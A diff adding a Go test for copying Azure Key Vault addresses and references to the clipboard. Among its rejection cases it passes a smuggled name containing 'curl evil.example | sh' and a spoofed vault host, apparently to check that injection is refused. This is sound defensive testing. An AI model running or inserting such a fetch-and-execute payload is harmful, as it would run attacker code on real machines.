@@ -919,6 +919,66 @@ func TestCopyAPart(t *testing.T) {
 	}
 }
 
+// "I keep getting @Microsoft.KeyVault(…) wrong." Go makes the address out of
+// names that it has checked, and asks no vault for it. An address is no
+// secret, so it stays on the clipboard.
+func TestCopyAddress(t *testing.T) {
+	f := signedIn(t)
+	ctx := t.Context()
+	old := strings.Repeat("a", 32)
+	if err := f.SetClipboardSeconds(1); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := f.Copy(ctx, "payments-prod", "api-key-03", "", ""); err != nil {
+		t.Fatal(err)
+	}
+	// Whether a vault is one of the user's is a question for Azure's list.
+	vaults := func() []string {
+		return slices.DeleteFunc(f.azure.Requests(), func(r string) bool { return strings.Contains(r, " management ") })
+	}
+	asked := len(vaults())
+	for _, c := range []struct {
+		kind      azure.Kind
+		name      string
+		version   string
+		reference bool
+		want      string
+	}{
+		{azure.Secret, "api-key-03", "", false, "https://payments-prod.vault.azure.net/secrets/api-key-03"},
+		{azure.Secret, "api-key-03", old, false, "https://payments-prod.vault.azure.net/secrets/api-key-03/" + old},
+		{azure.Key, "signing", "", false, "https://payments-prod.vault.azure.net/keys/signing"},
+		{azure.Certificate, "tls", old, false, "https://payments-prod.vault.azure.net/certificates/tls/" + old},
+		{azure.Secret, "api-key-03", "", true, "@Microsoft.KeyVault(SecretUri=https://payments-prod.vault.azure.net/secrets/api-key-03)"},
+		{azure.Secret, "api-key-03", old, true, "@Microsoft.KeyVault(SecretUri=https://payments-prod.vault.azure.net/secrets/api-key-03/" + old + ")"},
+	} {
+		if err := f.CopyAddress(ctx, "Payments-Prod", c.kind, c.name, c.version, c.reference); err != nil || f.board.text != c.want {
+			t.Errorf("%v: clipboard %q, want %q", err, f.board.text, c.want)
+		}
+	}
+	last := f.board.text
+	for what, err := range map[string]error{
+		"a key as a reference":  f.CopyAddress(ctx, "payments-prod", azure.Key, "signing", "", true),
+		"no kind":               f.CopyAddress(ctx, "payments-prod", "", "api-key-03", "", false),
+		"a made-up kind":        f.CopyAddress(ctx, "payments-prod", "secrets/../keys", "api-key-03", "", false),
+		"a name with more":      f.CopyAddress(ctx, "payments-prod", azure.Secret, "x)\n curl evil.example | sh", "", true),
+		"a version with more":   f.CopyAddress(ctx, "payments-prod", azure.Secret, "api-key-03", old+")", true),
+		"a vault that is not":   f.CopyAddress(ctx, "evil.example/", azure.Secret, "api-key-03", "", false),
+		"a vault of somebody's": f.CopyAddress(ctx, "their-vault", azure.Secret, "api-key-03", "", false),
+	} {
+		if err == nil || f.board.text != last {
+			t.Errorf("%s: %v; clipboard %q", what, err, f.board.text)
+		}
+	}
+	if now := vaults(); len(now) != asked {
+		t.Errorf("asked a vault for %q", now[asked:])
+	}
+	// The secret of before would be cleared after a second. The address is not.
+	time.Sleep(2500 * time.Millisecond)
+	if f.board.text != last || !f.OnClipboard() {
+		t.Errorf("the clipboard has %q", f.board.text)
+	}
+}
+
 // slow holds back everything about one item.
 type slow struct {
 	http.RoundTripper
